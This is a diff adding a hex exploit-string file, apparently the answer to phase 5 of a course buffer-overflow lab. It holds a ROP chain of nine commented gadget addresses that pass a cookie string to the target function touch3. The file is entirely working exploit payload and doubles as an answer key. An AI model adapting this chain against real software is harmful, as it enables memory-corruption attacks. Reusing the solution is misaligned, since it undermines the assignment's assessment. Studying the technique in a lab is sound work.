@@ -1,0 +1,52 @@
+/* Phase 5: ROP attack to call touch3 with cookie string */
+/* Cookie: 0x754e7ddd -> "754e7ddd" */
+/* 
+Gadgets:
+1. movq %rsp, %rax           @ 0x555555555d28
+2. movq %rax, %rdi           @ 0x555555555cc5
+3. popq %rax; nop; ret       @ 0x555555555ce6
+4. movl %eax, %ecx           @ 0x555555555dc7
+5. movl %ecx, %edx           @ 0x555555555d13
+6. movl %edx, %esi           @ 0x555555555d3d
+7. add_xy                    @ 0x555555555cf1
+8. movq %rax, %rdi           @ 0x555555555cc5
+9. touch3                    @ 0x555555555c24
+*/
+
+/* 24 bytes buffer padding */
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+00 00 00 00 00 00 00 00
+
+/* Gadget 1: movq %rsp, %rax */
+28 5d 55 55 55 55 00 00
+
+/* Gadget 2: movq %rax, %rdi - %rsp points here when captured */
+c5 5c 55 55 55 55 00 00
+
+/* Gadget 3: popq %rax */
+e6 5c 55 55 55 55 00 00
+
+/* Offset: 0x48 = 72 bytes */
+48 00 00 00 00 00 00 00
+
+/* Gadget 4: movl %eax, %ecx */
+c7 5d 55 55 55 55 00 00
+
+/* Gadget 5: movl %ecx, %edx */
+13 5d 55 55 55 55 00 00
+
+/* Gadget 6: movl %edx, %esi */
+3d 5d 55 55 55 55 00 00
+
+/* Gadget 7: add_xy */
+f1 5c 55 55 55 55 00 00
+
+/* Gadget 8: movq %rax, %rdi */
+c5 5c 55 55 55 55 00 00
+
+/* touch3 */
+24 5c 55 55 55 55 00 00
+
+/* Cookie string "754e7ddd\0" */
+37 35 34 65 37 64 64 64 00
